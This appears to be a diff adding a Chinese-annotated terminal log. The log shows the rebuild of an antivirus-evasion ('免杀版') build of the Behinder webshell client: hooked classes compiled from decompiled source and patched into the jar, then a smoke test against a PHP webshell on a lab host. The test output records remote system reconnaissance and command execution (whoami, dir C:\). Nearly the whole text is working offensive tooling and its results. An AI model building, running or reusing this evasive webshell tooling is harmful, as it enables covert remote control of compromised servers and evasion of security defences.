@@ -1,0 +1,23 @@
+== 1) 编译翻译层 + 挂钩后的 ShellService（openjdk17 --release 11，jar 内 javafx 为 major 55）==
+$ javac -encoding UTF-8 --release 11 -cp Behinder免杀版/Behinder.jar \
+      -d work/univ-build/out \
+      work/decompiled-src/net/rebeyond/behinder/core/UniversalTranslator.java \
+      work/decompiled-src/net/rebeyond/behinder/core/ShellService.java
+(无输出 = 编译通过，产物 2 个 class)
+
+== 2) 备份并替换 jar 内 class ==
+$ cp Behinder免杀版/Behinder.jar Behinder免杀版/Behinder.jar.bak-20261120
+$ cd work/univ-build/out && jar uf Behinder免杀版/Behinder.jar \
+      net/rebeyond/behinder/core/ShellService.class \
+      net/rebeyond/behinder/core/UniversalTranslator.class
+
+== 3) 冒烟（脱离 GUI 直接驱动 ShellService）==
+$ java -cp out;Behinder.jar Smoke2 http://192.168.142.137:8085/a_round2_form_encresp.php php php
+[echo] status=success msg=[CONNECTTEST123]
+[1] doConnect = true
+[2] osInfo = V0lOTlQ=        (b64 "WINNT")
+[2] currentPath = QzovdnQ=   (b64 "C:/vt")
+[2] arch = QU1ENjQ=          (b64 "AMD64")
+[2] driveList = QzosRDo=     (b64 "C:,D:")
+[3] runCmd whoami: status=success msg=[desktop-eju536h\vm]
+[4] runCmd dir C:\: status=success lines=14
